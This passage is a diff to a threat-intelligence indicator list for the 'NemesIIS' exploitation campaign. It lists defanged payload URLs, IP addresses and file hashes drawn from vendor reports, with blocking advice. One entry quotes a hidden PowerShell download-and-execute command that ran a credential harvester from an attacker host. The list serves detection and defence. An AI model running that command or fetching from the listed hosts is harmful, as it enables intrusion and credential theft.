+### `hxxps://pastebin[.]com/raw/FvX4YQcs`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): Pastebin paste of a batch file (SHA-1 `5220c679…`) that fetches the paste `eEebS72f`. The URL is taken from the hash's note; the CSV's URL row lists it inside a brace list. A public paste site: block the full URL.
+
+### `hxxps://pastebin[.]com/raw/eEebS72f`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "fetched by" the paste `FvX4YQcs`; holds an ASP file (SHA-1 `9fda2b3d…`). A public paste site: block the full URL.
+
+### `hxxps://pastebin[.]com/raw/h1NE2ku9`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): Pastebin paste holding an ASP file (SHA-1 `7793a247…`). A public paste site: block the full URL.
 
 ### `hxxps://pub-9156483da38d45109355f96a7ae12cc1[.]r2[.]dev/agent-windows-stable`
 
@@ -539,11 +916,65 @@ type: url · clusters: [C-05](clusters/C-05-tdgate-rust-tunnel-miner.md) (medium
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: download_url; first-hand, confidence high; Huntress IOC CSV, no description (vantage not stated): a second file on the Cloudflare R2 bucket that served the Rust miner dropper; Huntress does not describe it.
 
+### `hxxps://raw[.]githubusercontent[.]com/Hika-sec/potato-exploits/main/bin/SweetPotato/NtApiDotNet.dll`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `NtApiDotNet.dll` (SHA-1 `ce819c4f…`), a library of the public SweetPotato tool, from a public GitHub repository. Block the full URL only.
+
+### `hxxps://raw[.]githubusercontent[.]com/Hika-sec/potato-exploits/main/bin/SweetPotato/SweetPotato.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `SweetPotato.exe` (SHA-1 `db48fa89…`), the public privilege-escalation tool, from a public GitHub repository. Block the full URL only.
+
+### `hxxps://raw[.]githubusercontent[.]com/heker-pro/list-webshell/refs/heads/main/iis_webshell.aspx`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `iis_webshell.aspx` (SHA-1 `ace4e50f…`) from a public GitHub repository of web shells. GitHub is a parent platform: block the full URL only.
+
+### `hxxps://relay[.]coral-86[.]eu[.]org/nc.ps1`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `nc.ps1` (SHA-1 `9693fdfa…`), a cloud and Windows credential harvester; the CSV also lists the command `powershell -nop -ep bypass -w hid -c "iex((iwr -usebasicparsing <this URL>).content)` that ran it. eu[.]org is a free subdomain service (our note): block the full hostname.
+
+### `hxxps://ultimatesoft[.]net/dpapimig.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `dpapimig.exe` (SHA-1 `f1f6b8a4…`), which shares its name with a Windows DPAPI migration tool (our note).
+
+### `hxxps://ultimatesoft[.]net/extract64.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `extract64.exe`, also seen as `wsslogon.exe`; the CSV gives three SHA-1 hashes for it (`66b415d0…`, `e6e5165d…`, `20177aa4…`). Whether the domain is attacker-registered or compromised is not stated.
+
 ### `hxxps://un[.]info[.]np/users/app_protected_files/af8edbbd-f352-4266-b02d-8c58c5c2206b/profile/20261294730111.aspx`
 
 type: url
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: webshell; first-hand, confidence medium; Huntress IOC table and CSV (vantage not stated): location of the ASPX webshell (SHA-256 99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820). Huntress does not say whether the site is a compromised legitimate site, which its name suggests (our reading): block the full URL, not the domain.
+
+### `hxxps://webcast-lou-operating-fellowship[.]trycloudflare[.]com/py2bd/c2py38-v2.8.zip`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): package that `install_user.ps1` downloads and installs (SHA-1 `6c1e473a…`), through a Cloudflare quick tunnel (trycloudflare[.]com, a shared platform): block the full hostname, not the parent domain. The note defangs it as `https[:]//`.
+
+### `hxxps://wispy-glade-2b61[.]leovo9304[.]workers[.]dev/dl/w3pt3.exe`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served `w3pt3.exe` (SHA-1 `2ea8a01b…`). An attacker-chosen Cloudflare Workers host: block the full hostname, not `workers[.]dev`.
+
+### `hxxps://www[.]intranetntplc[.]com/meshagents?id=4&meshid=m3FH5eGx7ELM@KuUhOmVRKMsXP8df3O6ERszIj77B@ibk0fKsaIV2oae1VTh4zJE&installflags=0`
+
+type: url
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: download_url; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): served a mesh agent (SHA-1 `f335557e…`). Our note: `/meshagents` with a `meshid` is the agent download of a MeshCentral remote-management server, so this host very likely runs the attacker's MeshCentral; Sophos lists the URL both over HTTPS and with literal `@`. Whether the domain is attacker-registered is not stated.
 
 ## ip_port
 
@@ -562,8 +993,9 @@ type: ip_port
 
 ### `132.243.175[.]158:8008`
 
-type: ip_port
+type: ip_port · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
 
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-09; report date 2026-12-11; roles: payload_host; first-hand, confidence medium; Sophos (customer telemetry; report text): payload source of `certutil` downloads of `finalnimagent.exe` (saved as `iis2.exe`) and of a Base64-encoded file decoded to `conhost.exe`; each command wrote output and errors to files named `o` and `e` in the temporary folder and appended `nemesiis-end` to the output file (the C-07 output wrapper). Field Effect relays this (row `Field Effect (via Sophos)`): one sighting, not two. Hosting not stated.
 - [Field Effect (via Sophos)](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload_host; relayed, confidence medium; Field Effect credits Sophos (IOC table; vantage not stated): payload source. The same table credits Sophos with `certutil.exe` downloading `finalnimagent.exe` and saving it as `iis2.exe`; Field Effect does not say the two rows are one download. Hosting not stated.
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload_host; first-hand, confidence medium; Huntress IOC CSV, no description (vantage not stated); the report's IOC table shows it serving `FinalNimAgent.exe`. Hosting not stated.
 
@@ -682,7 +1114,8 @@ type: sha256 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (me
 
 type: sha256 · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium)
 
-- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: loader; first-hand, confidence high; Rapid7 (sample analysis): hash of `Wmdrb`, the obfuscated PowerShell loader fetched from hxxp://38.33.137[.]165:30858/Wmdrb, which runs a shellcode runner that injects the C-09 Cobalt Strike beacon.
+- [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: loader; first-hand, confidence high; Rapid7 (sample analysis): hash of `Wmdrb`, the obfuscated PowerShell loader fetched from hxxp://38.33.137[.]165:30858/Wmdrb, which runs a shellcode runner that injects the C-09 Cobalt Strike beacon.; SAME-EVENT?: Sophos (Sophos's IOC CSV of 2026-12-11 lists the same value with no date or activity, very likely copied from this list, our reading)
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11), row note "From Sophos telemetry" (Sophos customer telemetry; no date, host count or activity given): the SHA-256 of `Wmdrb`, the C-09 loader, as Rapid7 published it on 2026-12-09. Whether Sophos saw it in its own telemetry is unknown (our reading: possibly copied from Rapid7, so not counted as independent).; SAME-EVENT?: Rapid7 (very likely a copy of Rapid7's 2026-12-09 list, our reading, so the same sightings)
 
 ### `5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257`
 
@@ -716,7 +1149,7 @@ type: sha256 · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 
 ### `7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe`
 
-type: sha256
+type: sha256 · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
 
 - [Huntress](https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet); first reported 2026-12-10; report date 2026-12-12; roles: payload; first-hand, confidence high; Huntress IOC table and CSV (vantage not stated): `FinalNimAgent.exe`, served from hxxp://132.243.175[.]158:8008/FinalNimAgent.exe; Huntress gives no further description.
 
@@ -787,11 +1220,23 @@ type: sha256
 
 - [Field Effect](https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Field Effect (sample analysis, Variant E): `config_oegzvp.tmp` from `avkiller_2d.zip`, apparently an encrypted payload.
 
+### `b97191ad4bdd5a681304d037e1d09870dca0a82a7c35f98cdc69b3b53c770410`
+
+type: sha256
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: miner; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `winhost.exe` from hxxp://130.12.182[.]25:8080/winhost.exe; a later row calls a `winhost.exe` from the same URL "Monero miner related".
+
 ### `c172cb49d6d903249d222772f912abe5b8f0334d402eb0a7f8011ad4c949a7fe`
 
 type: sha256 · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 
 - [Unit 42](https://unit42.paloaltonetworks.com/nemesiis-cve-2026-142748/); first reported 2026-12-12; report date 2026-12-13; roles: ransom_note; first-hand, confidence high; Unit 42 IOC table (honeypot: Unit 42's unpatched Exchange server, our reading of the 2026-12-13 update): SHA-256 of the `README.md` ransom note, which contains the qTox contact ID.; first seen 2026-12-12
+
+### `cbbead3b9a7ca5f38ef307b5d42a08cf5344b64f0a149d629b33a9be7fb484a1`
+
+type: sha256
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: tool; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `gs-netcat_x86_64-cygwin_full.zip` from the public hackerschoice gsocket GitHub repository. A public tool: a match means the tool, not NemesIIS.
 
 ### `f004643fe2538eae4051661e0a567498d46c81c934bf0e0a8ea2ed454e39cc41`
 
@@ -808,17 +1253,413 @@ type: sha256 · clusters: [C-01](clusters/C-01-sorry-loader-kit.md) (high)
 
 ## sha1
 
+### `0b497049a8dc5d129c32c807e41e98413fcf0f37`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `install_user.ps1` from hxxp://64.120.92[.]37/py2bd/install_user.ps1; it downloads and installs `c2py-v5.22.zip` (`fd9d2cff…`) from the same host and `c2py38-v2.8.zip` (`6c1e473a…`) from a trycloudflare[.]com host.
+
 ### `184c24db0ae29cc0411c4e69675a94f40c16c224`
 
 type: sha1 · clusters: [C-09](clusters/C-09-cobalt-strike-swagger-beacon.md) (medium)
 
 - [Rapid7](https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/); first reported 2026-12-09; report date 2026-12-11; roles: loader; first-hand, confidence high; Rapid7 (sample analysis): hash of `Wmdrb`, the obfuscated PowerShell loader fetched from hxxp://38.33.137[.]165:30858/Wmdrb, which runs a shellcode runner that injects the C-09 Cobalt Strike beacon.
 
+### `18aae133bbda359c33b9287d953c5cac0d9d15ea`
+
+type: sha1 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): file `s` from hxxp://180.71.194[.]241:5999/s, the C-06 payload server; the CSV lists two hashes for this URL. Huntress says `/s` on port 4999 served the miner batch script `f`.
+
+### `1c285413dce8f9838b1210303bf9b79e7b19a2ff`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `install-1.bat` from hxxp://182.255.88[.]100/install-1.bat.
+
+### `1da69057c417995bc3f3a924a62573755c60d79d`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `nj8ao4.ps1` from hxxps://files[.]catbox[.]moe/nj8ao4.ps1, which references hxxps://169.254.169[.]254/metadata (our reading: a cloud-credential lookup).
+
+### `20177aa4f5930aa93c274d507c14cb7eea3f68ed`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `extract64.exe` from hxxps://ultimatesoft[.]net/extract64.exe, also seen as `wsslogon.exe`; the CSV lists three hashes for this URL.
+
+### `2890493ca9311eb0245cc0843fcb9538913933c1`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `rs_32efff721d97.exe` from hxxp://84.32.70[.]155:23457/rs_32efff721d97.exe. The CSV types this hash as `url`.
+
+### `2bbd56d0a1c88833c208ede121c687b9a1b76692`
+
+type: sha1 · clusters: [C-06](clusters/C-06-multi-port-payload-server.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): file `s` from hxxp://180.71.194[.]241:5999/s, the C-06 payload server; the CSV lists two hashes for this URL. Huntress says `/s` on port 4999 served the miner batch script `f`.
+
+### `2dcf95bc02e3078e30da9494d7effde22b0ff777`
+
+type: sha1 · clusters: [C-07](clusters/C-07-nemesiis-end-toolset.md) (medium)
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `1.ps1` from hxxp://45.86.68[.]64/1.ps1. Huntress lists SHA-256 `802d0178…` for `1.ps1` from the same host; the hash types differ, so the two cannot be compared.
+
+### `2ea8a01bad1fca56325171e4761d7d1a693345fc`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `opayload-forged-windows-amd64.exe`, from hxxps://wispy-glade-2b61[.]leovo9304[.]workers[.]dev/dl/w3pt3.exe.
+
+### `2fdcba80b8e47eaf551ced8f4f689f0b0953c787`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: webshell; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `w.aspx` from hxxp://70.34.206[.]199:8000/w.aspx. Our reading: a web shell (not stated).
+
+### `43b17c7e1c6eef3389c587cc5ef9ac64c0ee68a8`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `nemesiis.exe` from hxxps://neme[.]excellentboy[.]xyz/nemesiis.exe, also seen as `cookie_exporter.exe`.
+
+### `44de0cf8e71c10516105d2a59494b000c0db1fbe`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `dlllhost.exe` from hxxps://cloud[.]hello-guitar[.]com/apps/richdocumentscode/dlllhost.exe.
+
+### `4695bf3ad37a082ea70bb67dbd6cd13fccb7d00a`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `install-agent.ps1` from 38.55.133[.]238:32002/api/installer/download (URL truncated in the note).
+
+### `4ca0df84026a98d1b6dd9cd33d95a956d5a6da2b`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): labelled only `m15.dll`. Huntress's machineKey stealer (C-03) is an 8 KB DLL of that name, but Huntress publishes no hash, and a file name alone is not an overlap under our cluster rules, so it is unclustered.
+
+### `4f4ee9a85b6500f446cf36619c7c604fd6453e83`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: miner; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `winhost.exe` from hxxp://130.12.182[.]25:8080/winhost.exe, "Monero miner related".
+
+### `51dac89e5fbfa2e3bca3a955ee6c40485bc287d5`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): file `u` from hxxp://140.235.39[.]236/u; the CSV lists three different hashes for this URL.
+
+### `5220c679727d40d2d6a16609d7842a58e5523d4c`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): batch file in the Pastebin paste `FvX4YQcs` (hxxps://pastebin[.]com/raw/FvX4YQcs).
+
+### `5240a187b1ec3fe486ce8e63d455ea631e449558`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: webshell; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `nx.aspx`, "related to" the GitHub account Nxploited. Our reading: a web shell from a public exploit repository, so a match may mean the public tool, not one actor.
+
+### `53529c98f4595715c94dd62ec929f52e22de9679`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `d.bin` from hxxp://64.83.17[.]253:8000/t1/d.bin, decoded by `l.ps1`; the decrypted PowerShell (SHA-1 `ed719020…`) embeds a JSON configuration whose `url` is hxxp://64.83.17[.]253:8080/updates/check, with token, key, UUID and interval fields (values not given).
+
+### `543be03d27962f8b8cd57ec5693ffeeb226e62ad`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `avkiller_2d.zip` from hxxps://179.43.175[.]22[.]nip[.]io/dl/avkiller_2d.zip, the security-tool killer archive of Field Effect's Variant E (one server).
+
+### `5865b21160553cad959941fae83669f283d8ba9d`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `up.bin` from hxxp://103.142.212[.]35/up.bin (also seen as `Privcalc.dll`); the CSV lists two different hashes for this file name and URL.
+
+### `5abb22bac1acbcfc106038bb3319c70c6b101b4c`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `l.ps1` from hxxp://64.83.17[.]253:8000/t1/l.ps1, which decodes `d.bin`.
+
+### `5e12b91d81913f0e1df57035429eaa48faf9aa57`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `wd.ps1` from hxxps://167-114-187-145[.]sslip[.]io/wd.ps1, which downloads and runs a "suspicious" `kb.exe`, sets up registry persistence and configures WebSocket C2 connections.
+
+### `65265c8ab2ce937e5d1045c71c209b0a906c9fde`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `up.bin` from hxxp://103.142.212[.]35/up.bin (also seen as `Privcalc.dll`); the CSV lists two different hashes for this file name and URL.
+
+### `66b415d0a4a8b7143b32ce403dd164d9b4e743d3`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `extract64.exe` from hxxps://ultimatesoft[.]net/extract64.exe, also seen as `wsslogon.exe`; the CSV lists three hashes for this URL.
+
+### `6c1e473a323260ff52a70ce823693a19738408f8`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `c2py38-v2.8.zip`, downloaded and installed by `install_user.ps1` through a trycloudflare[.]com tunnel.
+
+### `71c77b7186620ac2c5402aa92495027b33ea3652`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `x.ps1` from hxxp://130.94.109[.]54/x.ps1, which references hxxp://130.94.109[.]54/i.ps1.
+
+### `73604c6d530d54b4f509cc99608ec12337713c71`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: tool; first-hand, confidence medium; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "Reverse Socks Proxy" downloaded from 84.32.70[.]155:23457/rs_pool_000.exe. Our note: Sophos's payload list names `ATK/RevSocks-D`, consistent with an open-source proxy; a match may mean the public tool.
+
+### `7552f7aa6d6522c9da82a27ca9f445738f0613e6`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-11; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-11) (vantage not stated): `7d7f94ffc8.ps1` from hxxp://167.172.148[.]209:80/7d7f94ffc8.ps1.
+
+### `7793a2475ea88959385b48bc7d2d08ed0c43b4b2`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): ASP file in the Pastebin paste `h1NE2ku9`. Our reading: probably a web shell (not stated).
+
+### `795fd9a07331c16eb6425d759c50321f07f41510`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: loader; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): `0zkly4.ps1` from hxxps://files[.]catbox[.]moe/0zkly4.ps1.
+
+### `79ecd4a9b6296c87a193077fee5cace2e12580a3`
+
+type: sha1
+
+- [Sophos](https://www.sophos.com/en-us/blog/nemesiis-exploitation-targets-asp-net-machine-keys); first reported 2026-12-10; report date 2026-12-11; roles: payload; first-hand, confidence high; Sophos IOC CSV (sophoslabs/IoCs, added 2026-12-10) (vantage not stated): "Related to v8agent.exe" (the payload of Field Effect's Variant E (one server)); the relation is not explained.
+
+### `8458f875669146f41ed8d00a8d30f97f594a2b4f`
+
+type: sha1
+
